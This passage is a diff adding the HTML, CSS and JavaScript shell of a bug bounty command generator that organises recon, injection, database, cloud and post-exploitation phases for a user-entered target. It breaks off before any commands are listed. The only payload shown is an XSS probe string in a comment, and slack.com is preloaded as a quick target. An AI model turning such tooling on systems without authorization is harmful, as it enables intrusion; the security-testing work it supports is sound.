@@ -1,0 +1,1746 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>BB-TOOLKIT // Bug Bounty Command Generator</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:ital,wght@0,300;0,400;0,500;0,700;0,800;1,400&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+<style>
+:root {
+  --bg: #080a0c;
+  --bg2: #0d1117;
+  --bg3: #111820;
+  --panel: #0e1521;
+  --border: #1a2740;
+  --border2: #1e3050;
+  --green: #00ff88;
+  --green2: #00cc6e;
+  --green3: #004422;
+  --cyan: #00d4ff;
+  --cyan2: #0099cc;
+  --orange: #ff8c42;
+  --red: #ff4560;
+  --yellow: #ffd60a;
+  --purple: #bd93f9;
+  --pink: #ff79c6;
+  --text: #c8d8e8;
+  --text2: #7a9ab8;
+  --text3: #3a5a78;
+  --mono: 'JetBrains Mono', 'Share Tech Mono', monospace;
+}
+
+*, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+html { scroll-behavior: smooth; }
+
+body {
+  font-family: var(--mono);
+  background: var(--bg);
+  color: var(--text);
+  min-height: 100vh;
+  overflow-x: hidden;
+  position: relative;
+}
+
+/* Scanline overlay */
+body::before {
+  content: '';
+  position: fixed;
+  inset: 0;
+  background: repeating-linear-gradient(
+    0deg,
+    transparent,
+    transparent 2px,
+    rgba(0,255,136,0.012) 2px,
+    rgba(0,255,136,0.012) 4px
+  );
+  pointer-events: none;
+  z-index: 999;
+}
+
+/* Grid background */
+body::after {
+  content: '';
+  position: fixed;
+  inset: 0;
+  background-image:
+    linear-gradient(rgba(0,212,255,0.04) 1px, transparent 1px),
+    linear-gradient(90deg, rgba(0,212,255,0.04) 1px, transparent 1px);
+  background-size: 40px 40px;
+  pointer-events: none;
+  z-index: 0;
+}
+
+.container { max-width: 1400px; margin: 0 auto; padding: 0 24px; position: relative; z-index: 1; }
+
+/* ─── HEADER ─── */
+header {
+  padding: 48px 0 32px;
+  border-bottom: 1px solid var(--border2);
+  position: relative;
+}
+
+.header-inner {
+  display: flex;
+  align-items: flex-start;
+  gap: 32px;
+  flex-wrap: wrap;
+}
+
+.logo-block { flex: 1; min-width: 300px; }
+
+.ascii-badge {
+  font-size: 9px;
+  line-height: 1.2;
+  color: var(--green);
+  opacity: 0.7;
+  letter-spacing: 0;
+  white-space: pre;
+  margin-bottom: 16px;
+  text-shadow: 0 0 8px var(--green);
+}
+
+.tool-title {
+  font-size: clamp(28px, 5vw, 52px);
+  font-weight: 800;
+  letter-spacing: -1px;
+  line-height: 1;
+  margin-bottom: 8px;
+}
+
+.tool-title .bracket { color: var(--text3); }
+.tool-title .name { color: var(--green); text-shadow: 0 0 20px rgba(0,255,136,0.4); }
+.tool-title .slash { color: var(--cyan); }
+
+.tool-subtitle {
+  font-size: 13px;
+  color: var(--text2);
+  letter-spacing: 2px;
+  text-transform: uppercase;
+}
+
+.header-stats {
+  display: flex;
+  gap: 16px;
+  flex-wrap: wrap;
+  align-items: flex-start;
+  margin-top: 8px;
+}
+
+.stat-pill {
+  padding: 4px 12px;
+  border: 1px solid;
+  font-size: 11px;
+  letter-spacing: 1px;
+  text-transform: uppercase;
+}
+.stat-pill.g { border-color: var(--green3); color: var(--green2); background: rgba(0,255,136,0.05); }
+.stat-pill.c { border-color: #003344; color: var(--cyan2); background: rgba(0,212,255,0.05); }
+.stat-pill.o { border-color: #332200; color: var(--orange); background: rgba(255,140,66,0.05); }
+
+/* ─── DOMAIN INPUT ─── */
+.input-section {
+  padding: 40px 0;
+  border-bottom: 1px solid var(--border);
+}
+
+.input-section h2 {
+  font-size: 13px;
+  color: var(--cyan);
+  letter-spacing: 3px;
+  text-transform: uppercase;
+  margin-bottom: 20px;
+}
+.input-section h2::before { content: '> '; color: var(--green); }
+
+.domain-input-wrap {
+  display: flex;
+  flex-direction: column;
+  gap: 12px;
+  max-width: 900px;
+}
+
+.domain-label {
+  font-size: 11px;
+  color: var(--text2);
+  letter-spacing: 1px;
+}
+
+.terminal-input-row {
+  display: flex;
+  align-items: stretch;
+  gap: 0;
+  border: 1px solid var(--border2);
+  background: var(--bg2);
+  overflow: hidden;
+  transition: border-color 0.2s;
+}
+.terminal-input-row:focus-within { border-color: var(--green); box-shadow: 0 0 12px rgba(0,255,136,0.1); }
+
+.terminal-prompt {
+  padding: 14px 16px;
+  background: var(--bg3);
+  color: var(--green);
+  font-size: 14px;
+  border-right: 1px solid var(--border2);
+  white-space: nowrap;
+  display: flex;
+  align-items: center;
+}
+
+#domainInput {
+  flex: 1;
+  background: transparent;
+  border: none;
+  outline: none;
+  padding: 14px 16px;
+  font-family: var(--mono);
+  font-size: 14px;
+  color: var(--text);
+  caret-color: var(--green);
+}
+#domainInput::placeholder { color: var(--text3); }
+
+.btn-generate {
+  padding: 14px 28px;
+  background: var(--green);
+  color: #000;
+  border: none;
+  font-family: var(--mono);
+  font-size: 13px;
+  font-weight: 700;
+  letter-spacing: 1px;
+  cursor: pointer;
+  text-transform: uppercase;
+  transition: all 0.15s;
+  white-space: nowrap;
+}
+.btn-generate:hover { background: #00ffaa; box-shadow: 0 0 20px rgba(0,255,136,0.4); }
+.btn-generate:active { transform: scale(0.98); }
+
+.domain-hint {
+  font-size: 11px;
+  color: var(--text3);
+}
+.domain-hint span { color: var(--text2); }
+
+.domain-tags {
+  display: flex;
+  flex-wrap: wrap;
+  gap: 8px;
+  margin-top: 8px;
+}
+.domain-tag {
+  display: flex;
+  align-items: center;
+  gap: 8px;
+  padding: 4px 10px;
+  background: rgba(0,255,136,0.08);
+  border: 1px solid rgba(0,255,136,0.2);
+  font-size: 12px;
+  color: var(--green);
+}
+.domain-tag button {
+  background: none;
+  border: none;
+  color: var(--red);
+  cursor: pointer;
+  font-size: 14px;
+  line-height: 1;
+  padding: 0;
+}
+
+/* ─── QUICK SELECT ─── */
+.quick-targets {
+  display: flex;
+  gap: 8px;
+  flex-wrap: wrap;
+  margin-top: 12px;
+}
+.quick-btn {
+  padding: 4px 12px;
+  background: rgba(0,212,255,0.06);
+  border: 1px solid rgba(0,212,255,0.2);
+  color: var(--cyan2);
+  font-family: var(--mono);
+  font-size: 11px;
+  cursor: pointer;
+  transition: all 0.15s;
+}
+.quick-btn:hover { background: rgba(0,212,255,0.15); border-color: var(--cyan2); color: var(--cyan); }
+
+/* ─── OUTPUT AREA ─── */
+#outputArea { display: none; padding-bottom: 80px; }
+#outputArea.visible { display: block; }
+
+.output-header {
+  padding: 32px 0 24px;
+  display: flex;
+  align-items: center;
+  gap: 16px;
+  flex-wrap: wrap;
+}
+
+.output-header h2 {
+  font-size: 18px;
+  color: var(--text);
+  font-weight: 700;
+}
+
+.target-badges {
+  display: flex;
+  flex-wrap: wrap;
+  gap: 6px;
+}
+.target-badge {
+  padding: 3px 10px;
+  background: rgba(0,255,136,0.1);
+  border: 1px solid var(--green3);
+  color: var(--green);
+  font-size: 12px;
+}
+
+/* ─── PHASE TABS ─── */
+.phase-nav {
+  position: sticky;
+  top: 0;
+  z-index: 100;
+  background: rgba(8,10,12,0.95);
+  backdrop-filter: blur(10px);
+  border-bottom: 1px solid var(--border2);
+  overflow-x: auto;
+  scrollbar-width: none;
+}
+.phase-nav::-webkit-scrollbar { display: none; }
+
+.phase-tabs {
+  display: flex;
+  gap: 0;
+  min-width: max-content;
+}
+
+.phase-tab {
+  padding: 12px 18px;
+  background: none;
+  border: none;
+  border-bottom: 2px solid transparent;
+  color: var(--text3);
+  font-family: var(--mono);
+  font-size: 11px;
+  letter-spacing: 1px;
+  text-transform: uppercase;
+  cursor: pointer;
+  transition: all 0.15s;
+  white-space: nowrap;
+  border-right: 1px solid var(--border);
+}
+.phase-tab:hover { color: var(--text2); background: rgba(255,255,255,0.03); }
+.phase-tab.active {
+  color: var(--green);
+  border-bottom-color: var(--green);
+  background: rgba(0,255,136,0.04);
+}
+
+.phase-tab .phase-num {
+  font-size: 10px;
+  color: var(--text3);
+  margin-right: 6px;
+}
+.phase-tab.active .phase-num { color: var(--green2); }
+
+/* ─── PHASE CONTENT ─── */
+.phase-panel { display: none; padding: 32px 0; }
+.phase-panel.active { display: block; }
+
+.phase-intro {
+  padding: 16px 20px;
+  background: rgba(0,212,255,0.05);
+  border-left: 3px solid var(--cyan);
+  margin-bottom: 28px;
+  font-size: 13px;
+  color: var(--text2);
+  line-height: 1.7;
+}
+.phase-intro strong { color: var(--cyan); }
+
+/* ─── COMMAND GROUPS ─── */
+.cmd-group {
+  margin-bottom: 32px;
+}
+
+.cmd-group-header {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+  margin-bottom: 16px;
+  padding-bottom: 8px;
+  border-bottom: 1px solid var(--border);
+}
+
+.cmd-group-title {
+  font-size: 14px;
+  font-weight: 700;
+  color: var(--orange);
+  letter-spacing: 1px;
+}
+
+.cmd-group-tag {
+  padding: 2px 8px;
+  font-size: 10px;
+  letter-spacing: 1px;
+  text-transform: uppercase;
+}
+.tag-passive { background: rgba(0,255,136,0.1); color: var(--green2); border: 1px solid var(--green3); }
+.tag-active  { background: rgba(255,69,96,0.1); color: var(--red); border: 1px solid rgba(255,69,96,0.3); }
+.tag-web     { background: rgba(0,212,255,0.1); color: var(--cyan); border: 1px solid rgba(0,212,255,0.25); }
+.tag-db      { background: rgba(189,147,249,0.1); color: var(--purple); border: 1px solid rgba(189,147,249,0.25); }
+.tag-cloud   { background: rgba(255,140,66,0.1); color: var(--orange); border: 1px solid rgba(255,140,66,0.25); }
+.tag-exploit { background: rgba(255,69,96,0.15); color: #ff8a9a; border: 1px solid rgba(255,69,96,0.35); }
+.tag-auto    { background: rgba(255,214,10,0.1); color: var(--yellow); border: 1px solid rgba(255,214,10,0.25); }
+
+/* ─── COMMAND CARD ─── */
+.cmd-card {
+  background: var(--panel);
+  border: 1px solid var(--border);
+  margin-bottom: 12px;
+  transition: border-color 0.15s;
+  overflow: hidden;
+}
+.cmd-card:hover { border-color: var(--border2); }
+
+.cmd-card-head {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  padding: 10px 16px;
+  background: rgba(255,255,255,0.02);
+  border-bottom: 1px solid var(--border);
+  gap: 12px;
+  flex-wrap: wrap;
+}
+
+.cmd-tool-name {
+  font-size: 12px;
+  font-weight: 700;
+  color: var(--cyan);
+  text-transform: uppercase;
+  letter-spacing: 1px;
+}
+
+.cmd-description {
+  font-size: 11px;
+  color: var(--text2);
+  flex: 1;
+}
+
+.cmd-severity {
+  padding: 2px 8px;
+  font-size: 10px;
+  font-weight: 700;
+  letter-spacing: 1px;
+  text-transform: uppercase;
+  border: 1px solid;
+  white-space: nowrap;
+}
+.sev-info     { color: #64b5f6; border-color: #1a3a5c; background: rgba(100,181,246,0.07); }
+.sev-low      { color: var(--green2); border-color: var(--green3); background: rgba(0,204,110,0.07); }
+.sev-medium   { color: var(--yellow); border-color: #332800; background: rgba(255,214,10,0.07); }
+.sev-high     { color: var(--orange); border-color: #331800; background: rgba(255,140,66,0.07); }
+.sev-critical { color: var(--red); border-color: #330011; background: rgba(255,69,96,0.07); }
+
+.cmd-actions {
+  display: flex;
+  gap: 6px;
+  align-items: center;
+}
+
+.btn-copy {
+  padding: 5px 12px;
+  background: rgba(0,255,136,0.08);
+  border: 1px solid rgba(0,255,136,0.2);
+  color: var(--green2);
+  font-family: var(--mono);
+  font-size: 10px;
+  letter-spacing: 1px;
+  text-transform: uppercase;
+  cursor: pointer;
+  transition: all 0.15s;
+  white-space: nowrap;
+}
+.btn-copy:hover { background: rgba(0,255,136,0.18); border-color: var(--green); color: var(--green); }
+.btn-copy.copied { background: rgba(0,255,136,0.2); color: var(--green); }
+
+.btn-save {
+  padding: 5px 12px;
+  background: rgba(0,212,255,0.06);
+  border: 1px solid rgba(0,212,255,0.2);
+  color: var(--cyan2);
+  font-family: var(--mono);
+  font-size: 10px;
+  letter-spacing: 1px;
+  text-transform: uppercase;
+  cursor: pointer;
+  transition: all 0.15s;
+  white-space: nowrap;
+}
+.btn-save:hover { background: rgba(0,212,255,0.15); border-color: var(--cyan); color: var(--cyan); }
+
+.cmd-body { padding: 16px; }
+
+.cmd-code {
+  background: #050708;
+  border: 1px solid #111c2a;
+  padding: 12px 16px;
+  font-family: var(--mono);
+  font-size: 12.5px;
+  color: var(--text);
+  white-space: pre-wrap;
+  word-break: break-all;
+  line-height: 1.7;
+  margin-bottom: 10px;
+  position: relative;
+}
+
+.cmd-code .var { color: #ffd670; }
+.cmd-code .flag { color: var(--cyan2); }
+.cmd-code .comment { color: #3a5a78; font-style: italic; }
+.cmd-code .string { color: #a8ff78; }
+.cmd-code .tool  { color: var(--orange); font-weight: 700; }
+
+.cmd-explain {
+  font-size: 11.5px;
+  color: var(--text2);
+  line-height: 1.7;
+  padding: 10px 0 0;
+  border-top: 1px solid var(--border);
+}
+.cmd-explain .highlight { color: var(--yellow); }
+.cmd-explain .flag-explain { color: var(--cyan2); }
+.cmd-explain strong { color: var(--text); }
+
+/* ─── VULN CARDS ─── */
+.vuln-grid {
+  display: grid;
+  grid-template-columns: repeat(auto-fill, minmax(300px, 1fr));
+  gap: 16px;
+  margin-bottom: 28px;
+}
+
+.vuln-card {
+  background: var(--panel);
+  border: 1px solid var(--border);
+  padding: 20px;
+  cursor: pointer;
+  transition: all 0.2s;
+  position: relative;
+  overflow: hidden;
+}
+.vuln-card::before {
+  content: '';
+  position: absolute;
+  top: 0; left: 0;
+  width: 3px; height: 100%;
+}
+.vuln-card.v-xss::before { background: var(--orange); }
+.vuln-card.v-sqli::before { background: var(--purple); }
+.vuln-card.v-ssrf::before { background: var(--red); }
+.vuln-card.v-idor::before { background: var(--cyan); }
+.vuln-card.v-xxe::before { background: var(--yellow); }
+.vuln-card.v-ssti::before { background: var(--pink); }
+.vuln-card.v-lfi::before { background: var(--green); }
+.vuln-card.v-cors::before { background: #7c83fd; }
+.vuln-card.v-oauth::before { background: #ff9f43; }
+.vuln-card.v-rce::before { background: var(--red); }
+.vuln-card.v-sub::before { background: var(--cyan2); }
+.vuln-card.v-jwt::before { background: var(--purple); }
+
+.vuln-card:hover { border-color: var(--border2); background: rgba(255,255,255,0.02); transform: translateY(-1px); }
+
+.vuln-name { font-size: 14px; font-weight: 700; color: var(--text); margin-bottom: 6px; }
+.vuln-full { font-size: 11px; color: var(--text2); margin-bottom: 10px; }
+.vuln-impact {
+  display: inline-block;
+  padding: 2px 8px;
+  font-size: 10px;
+  font-weight: 700;
+  letter-spacing: 1px;
+  text-transform: uppercase;
+  margin-bottom: 10px;
+}
+.vuln-desc { font-size: 11.5px; color: var(--text2); line-height: 1.6; }
+
+/* ─── BASH SCRIPT SECTION ─── */
+.bash-section {
+  padding: 32px 0;
+  border-top: 1px solid var(--border2);
+}
+
+.bash-header {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  margin-bottom: 24px;
+  flex-wrap: wrap;
+  gap: 16px;
+}
+
+.bash-title {
+  font-size: 18px;
+  font-weight: 700;
+  color: var(--yellow);
+}
+.bash-title::before { content: '#!/bin/bash  '; color: var(--text3); font-size: 14px; }
+
+.btn-download-bash {
+  padding: 10px 20px;
+  background: rgba(255,214,10,0.1);
+  border: 1px solid rgba(255,214,10,0.3);
+  color: var(--yellow);
+  font-family: var(--mono);
+  font-size: 12px;
+  font-weight: 700;
+  letter-spacing: 1px;
+  text-transform: uppercase;
+  cursor: pointer;
+  transition: all 0.15s;
+}
+.btn-download-bash:hover { background: rgba(255,214,10,0.2); box-shadow: 0 0 16px rgba(255,214,10,0.2); }
+
+.bash-script-block {
+  background: #030405;
+  border: 1px solid #1a2233;
+  padding: 24px;
+  font-size: 12px;
+  line-height: 1.8;
+  color: #c0d8f0;
+  white-space: pre;
+  overflow-x: auto;
+  font-family: var(--mono);
+  border-left: 3px solid var(--yellow);
+}
+
+.bash-script-block .sh-comment { color: #3a5a78; font-style: italic; }
+.bash-script-block .sh-var     { color: #ffd670; }
+.bash-script-block .sh-func    { color: var(--cyan); font-weight: 700; }
+.bash-script-block .sh-cmd     { color: var(--orange); }
+.bash-script-block .sh-str     { color: #a8ff78; }
+.bash-script-block .sh-flag    { color: #7eb8d4; }
+.bash-script-block .sh-echo    { color: var(--green2); }
+.bash-script-block .sh-kw      { color: var(--purple); }
+
+/* ─── FOOTER ─── */
+footer {
+  padding: 24px 0;
+  border-top: 1px solid var(--border);
+  text-align: center;
+  font-size: 11px;
+  color: var(--text3);
+}
+footer span { color: var(--text2); }
+
+/* ─── SCROLLBAR ─── */
+::-webkit-scrollbar { width: 6px; height: 6px; }
+::-webkit-scrollbar-track { background: var(--bg2); }
+::-webkit-scrollbar-thumb { background: var(--border2); }
+::-webkit-scrollbar-thumb:hover { background: #2a4060; }
+
+/* ─── TOAST ─── */
+.toast {
+  position: fixed;
+  bottom: 24px;
+  right: 24px;
+  padding: 12px 20px;
+  background: var(--bg3);
+  border: 1px solid var(--green);
+  color: var(--green);
+  font-size: 12px;
+  z-index: 9999;
+  transform: translateY(60px);
+  opacity: 0;
+  transition: all 0.3s;
+  pointer-events: none;
+}
+.toast.show { transform: translateY(0); opacity: 1; }
+
+/* ─── GLITCH TITLE ─── */
+@keyframes glitch1 {
+  0%,90%,100% { clip-path: none; transform: none; }
+  92% { clip-path: polygon(0 20%, 100% 20%, 100% 40%, 0 40%); transform: translate(-2px); }
+  94% { clip-path: polygon(0 60%, 100% 60%, 100% 80%, 0 80%); transform: translate(2px); }
+  96% { clip-path: polygon(0 5%, 100% 5%, 100% 20%, 0 20%); transform: translate(-1px); }
+}
+
+.glitch { animation: glitch1 8s infinite; }
+
+/* ─── PROGRESS BAR ─── */
+.loading-bar {
+  height: 2px;
+  background: linear-gradient(90deg, var(--green), var(--cyan));
+  width: 0;
+  transition: width 0.4s ease;
+  position: fixed;
+  top: 0; left: 0; right: 0;
+  z-index: 9998;
+  box-shadow: 0 0 6px var(--green);
+}
+
+/* ─── RESPONSIVE ─── */
+@media (max-width: 700px) {
+  .vuln-grid { grid-template-columns: 1fr; }
+  .phase-tab { padding: 10px 12px; font-size: 10px; }
+  .cmd-card-head { flex-direction: column; align-items: flex-start; }
+  .tool-title { font-size: 28px; }
+}
+</style>
+</head>
+<body>
+
+<div class="loading-bar" id="loadingBar"></div>
+<div class="toast" id="toast"></div>
+
+<div class="container">
+  <!-- HEADER -->
+  <header>
+    <div class="header-inner">
+      <div class="logo-block">
+        <pre class="ascii-badge">██████╗ ██████╗       ████████╗██╗  ██╗
+██╔══██╗██╔══██╗         ██╔══╝██║ ██╔╝
+██████╔╝██████╔╝█████╗   ██║   █████╔╝
+██╔══██╗██╔══██╗╚════╝   ██║   ██╔═██╗
+██████╔╝██████╔╝         ██║   ██║  ██╗
+╚═════╝ ╚═════╝          ╚═╝   ╚═╝  ╚═╝</pre>
+        <div class="tool-title">
+          <span class="bracket">[</span><span class="name glitch">BB-TOOLKIT</span><span class="bracket">]</span><span class="slash"> //</span>
+        </div>
+        <div class="tool-subtitle">Bug Bounty &amp; Penetration Testing Command Generator</div>
+      </div>
+      <div style="display:flex;flex-direction:column;gap:8px;justify-content:flex-end;">
+        <div class="header-stats">
+          <span class="stat-pill g">◈ 200+ Commands</span>
+          <span class="stat-pill c">◈ 12 Vuln Types</span>
+          <span class="stat-pill o">◈ Auto Bash Script</span>
+        </div>
+        <div class="header-stats">
+          <span class="stat-pill g">◈ All Phases Covered</span>
+          <span class="stat-pill c">◈ Framework Detection</span>
+          <span class="stat-pill o">◈ DB &amp; Cloud Attacks</span>
+        </div>
+      </div>
+    </div>
+  </header>
+
+  <!-- DOMAIN INPUT -->
+  <section class="input-section">
+    <h2>Target Configuration</h2>
+
+    <div class="domain-input-wrap">
+      <div class="domain-label">// ENTER TARGET DOMAIN(S) — press Enter or click Generate</div>
+      <div class="terminal-input-row">
+        <div class="terminal-prompt">~/bb$&nbsp;</div>
+        <input
+          type="text"
+          id="domainInput"
+          placeholder="target.com   OR   sub.target.com   OR   192.168.1.1"
+          autocomplete="off"
+          spellcheck="false"
+        />
+        <button class="btn-generate" onclick="addDomain()">[ + ADD ]</button>
+        <button class="btn-generate" style="background:#00d4ff;" onclick="generateAll()">[ GENERATE ]</button>
+      </div>
+      <div class="domain-hint">
+        Supports: <span>single domain</span>, <span>wildcard (*.example.com)</span>, <span>IP address</span>, <span>multiple domains</span>
+      </div>
+      <div id="domainTags" class="domain-tags"></div>
+
+      <div class="quick-targets">
+        <span style="font-size:11px;color:var(--text3);margin-right:4px;">Quick Load:</span>
+        <button class="quick-btn" onclick="loadExample('slack.com')">slack.com</button>
+        <button class="quick-btn" onclick="loadExample('api.slack.com')">api.slack.com</button>
+        <button class="quick-btn" onclick="loadExample('example.com')">example.com</button>
+        <button class="quick-btn" onclick="loadExample('target.htb')">target.htb</button>
+        <button class="quick-btn" onclick="loadExample('10.10.10.1')">10.10.10.1</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- OUTPUT -->
+  <div id="outputArea">
+
+    <div class="output-header">
+      <h2>// Generated Commands for:</h2>
+      <div class="target-badges" id="targetBadges"></div>
+    </div>
+
+    <!-- PHASE NAV -->
+    <nav class="phase-nav">
+      <div class="phase-tabs" id="phaseTabs">
+        <button class="phase-tab active" onclick="showPhase(0)" id="tab0"><span class="phase-num">01</span>PASSIVE RECON</button>
+        <button class="phase-tab" onclick="showPhase(1)" id="tab1"><span class="phase-num">02</span>PORT SCAN</button>
+        <button class="phase-tab" onclick="showPhase(2)" id="tab2"><span class="phase-num">03</span>WEB ENUM</button>
+        <button class="phase-tab" onclick="showPhase(3)" id="tab3"><span class="phase-num">04</span>VULN SCAN</button>
+        <button class="phase-tab" onclick="showPhase(4)" id="tab4"><span class="phase-num">05</span>XSS / INJECT</button>
+        <button class="phase-tab" onclick="showPhase(5)" id="tab5"><span class="phase-num">06</span>AUTH / API</button>
+        <button class="phase-tab" onclick="showPhase(6)" id="tab6"><span class="phase-num">07</span>DATABASE</button>
+        <button class="phase-tab" onclick="showPhase(7)" id="tab7"><span class="phase-num">08</span>CLOUD / AWS</button>
+        <button class="phase-tab" onclick="showPhase(8)" id="tab8"><span class="phase-num">09</span>FRAMEWORKS</button>
+        <button class="phase-tab" onclick="showPhase(9)" id="tab9"><span class="phase-num">10</span>POST-EXPLOIT</button>
+        <button class="phase-tab" onclick="showPhase(10)" id="tab10"><span class="phase-num">11</span>VULN TYPES</button>
+        <button class="phase-tab" onclick="showPhase(11)" id="tab11"><span class="phase-num">12</span>AUTO SCRIPT</button>
+      </div>
+    </nav>
+
+    <div id="phaseContent"></div>
+  </div>
+</div>
+
+<footer>
+  <div class="container">
+    <span>BB-TOOLKIT</span> // For authorized security research only. Always get written permission before testing. //
+    <span>Compiled from public CVE databases, OWASP, HackerOne disclosures &amp; engineering docs.</span>
+  </div>
+</footer>
+
+<script>
+// ─── STATE ───────────────────────────────────────────────
+let domains = [];
+let currentPhase = 0;
+
+// ─── SAFE ESCAPE FUNCTIONS ───────────────────────────────
+function escapeHtml(str) {
+  if (!str) return '';
+  const map = {
+    '&': '&amp;',
+    '<': '&lt;',
+    '>': '&gt;',
+    '"': '&quot;',
+    "'": '&#x27;'
+  };
+  return str.replace(/[&<>"']/g, m => map[m]);
+}
+
+// ─── DOMAIN MANAGEMENT ───────────────────────────────────
+function addDomain() {
+  const input = document.getElementById('domainInput');
+  const val = input.value.trim().replace(/https?:\/\//,'').replace(/\/.*$/,'');
+  if (!val) return;
+  if (!domains.includes(val)) {
+    domains.push(val);
+    renderDomainTags();
+  }
+  input.value = '';
+  input.focus();
+}
+
+document.addEventListener('DOMContentLoaded', function() {
+  const domainInput = document.getElementById('domainInput');
+  if (domainInput) {
+    domainInput.addEventListener('keydown', e => {
+      if (e.key === 'Enter') addDomain();
+    });
+  }
+});
+
+function removeDomain(i) {
+  domains.splice(i, 1);
+  renderDomainTags();
+}
+
+function renderDomainTags() {
+  const wrap = document.getElementById('domainTags');
+  wrap.innerHTML = domains.map((d,i) =>
+    `<div class="domain-tag">${escapeHtml(d)}<button onclick="removeDomain(${i})">×</button></div>`
+  ).join('');
+}
+
+function loadExample(d) {
+  if (!domains.includes(d)) {
+    domains.push(d);
+    renderDomainTags();
+  }
+}
+
+// ─── GENERATE ────────────────────────────────────────────
+function generateAll() {
+  const input = document.getElementById('domainInput');
+  const inputVal = input.value.trim().replace(/https?:\/\//,'').replace(/\/.*$/,'');
+  if (inputVal && !domains.includes(inputVal)) {
+    domains.push(inputVal);
+    input.value = '';
+  }
+  if (domains.length === 0) { showToast('⚠ Enter at least one domain'); return; }
+
+  // loading bar animation
+  const bar = document.getElementById('loadingBar');
+  bar.style.width = '0'; 
+  setTimeout(() => bar.style.width = '40%', 50);
+  setTimeout(() => bar.style.width = '80%', 200);
+  setTimeout(() => bar.style.width = '100%', 400);
+  setTimeout(() => { bar.style.width = '0'; bar.style.transition = 'none'; setTimeout(() => bar.style.transition = 'width 0.4s ease', 50); }, 700);
+
+  renderDomainTags();
+  const badges = document.getElementById('targetBadges');
+  badges.innerHTML = domains.map(d => `<span class="target-badge">${escapeHtml(d)}</span>`).join('');
+
+  const area = document.getElementById('outputArea');
+  area.classList.add('visible');
+  renderPhase(0);
+  showPhase(0);
+  setTimeout(() => area.scrollIntoView({ behavior: 'smooth', block: 'start' }), 100);
+}
+
+// ─── PHASE NAVIGATION ────────────────────────────────────
+function showPhase(idx) {
+  currentPhase = idx;
+  document.querySelectorAll('.phase-tab').forEach((t,i) => t.classList.toggle('active', i===idx));
+  renderPhase(idx);
+}
+
+function renderPhase(idx) {
+  const content = document.getElementById('phaseContent');
+  const phases = [
+    renderPassiveRecon,
+    renderPortScan,
+    renderWebEnum,
+    renderVulnScan,
+    renderXssInject,
+    renderAuthApi,
+    renderDatabase,
+    renderCloud,
+    renderFrameworks,
+    renderPostExploit,
+    renderVulnTypes,
+    renderAutoScript,
+  ];
+  content.innerHTML = '';
+  const panel = document.createElement('div');
+  panel.className = 'phase-panel active';
+  if (typeof phases[idx] === 'function') {
+    panel.innerHTML = phases[idx]();
+  } else {
+    panel.innerHTML = '<div class="phase-intro"><strong>Error:</strong> Phase not found.</div>';
+  }
+  content.appendChild(panel);
+}
+
+// ─── HELPERS ─────────────────────────────────────────────
+const D = () => domains[0] || 'TARGET';
+const DS = () => domains.join(' ');
+const Ds = () => domains.map(d => `"${d}"`).join(' ');
+
+function makeCard({ tool, desc, severity, type, cmd, explain, saveAs }) {
+  const sevClass = {info:'sev-info',low:'sev-low',medium:'sev-medium',high:'sev-high',critical:'sev-critical'}[severity] || 'sev-info';
+  const tagClass = {passive:'tag-passive',active:'tag-active',web:'tag-web',db:'tag-db',cloud:'tag-cloud',exploit:'tag-exploit',auto:'tag-auto'}[type] || 'tag-web';
+  const id = 'cmd_' + Math.random().toString(36).substr(2,8);
+  // Escape user-controlled / potentially dangerous content
+  const safeDesc    = escapeHtml(desc);
+  const safeTool    = escapeHtml(tool);
+  const safeCmd     = escapeHtml(cmd);   // ← CRITICAL: cmd contains raw payloads like <script>alert(1)<\/script>
+  // explain contains intentional developer-authored HTML (<span class="highlight">, <strong>, etc.)
+  // It is NOT user input, so we allow it through as-is.
+  const safeId      = escapeHtml(id);
+  const safeSaveAs  = escapeHtml(saveAs || tool);
+  return `
+<div class="cmd-card">
+  <div class="cmd-card-head">
+    <span class="cmd-tool-name">${safeTool}</span>
+    <span class="cmd-description">${safeDesc}</span>
+    <span class="cmd-severity ${sevClass}">${severity.toUpperCase()}</span>
+    <div class="cmd-actions">
+      <button class="btn-copy" onclick="copyCmd('${safeId}', this)">[ COPY ]</button>
+      <button class="btn-save" onclick="saveCmd('${safeId}','${safeSaveAs}')">[ SAVE ]</button>
+    </div>
+  </div>
+  <div class="cmd-body">
+    <div class="cmd-code" id="${safeId}">${safeCmd}</div>
+    <div class="cmd-explain">${explain}</div>
+  </div>
+</div>`;
+}
+
+function group(title, tag, cards) {
+  return `<div class="cmd-group">
+  <div class="cmd-group-header">
+    <span class="cmd-group-title">// ${escapeHtml(title)}</span>
+    <span class="cmd-group-tag ${tag}">${escapeHtml(tag.toUpperCase())}</span>
+  </div>
+  ${cards.join('')}
+</div>`;
+}
+
+function intro(text) {
+  return `<div class="phase-intro">${text}</div>`;
+}
+
+function copyCmd(id, btn) {
+  const el = document.getElementById(id);
+  if (!el) return;
+  navigator.clipboard.writeText(el.innerText).then(() => {
+    btn.textContent = '[ ✓ COPIED ]';
+    btn.classList.add('copied');
+    setTimeout(() => { btn.textContent = '[ COPY ]'; btn.classList.remove('copied'); }, 2000);
+    showToast('✓ Command copied to clipboard');
+  }).catch(err => {
+    showToast('⚠ Copy failed. Try manual selection.');
+  });
+}
+
+function saveCmd(id, name) {
+  const el = document.getElementById(id);
+  if (!el) return;
+  const blob = new Blob([el.innerText], { type: 'text/plain' });
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(blob);
+  a.download = `${name.toLowerCase().replace(/\s+/g,'_')}_${D()}.sh`;
+  a.click();
+  showToast(`✓ Saved as ${name.toLowerCase()}_${D()}.sh`);
+}
+
+function showToast(msg) {
+  const t = document.getElementById('toast');
+  t.textContent = msg;
+  t.classList.add('show');
+  setTimeout(() => t.classList.remove('show'), 3000);
+}
+
+// ─── PHASE 1: PASSIVE RECON ──────────────────────────────
+function renderPassiveRecon() {
+  const d = D();
+  return intro(`<strong>Passive Reconnaissance</strong> — Gather information about the target <strong>${escapeHtml(d)}</strong> without sending a single packet. Uses OSINT, certificate transparency, DNS records, and public databases. <strong>Zero risk of detection.</strong>`) +
+  group('Subdomain Enumeration', 'passive', [
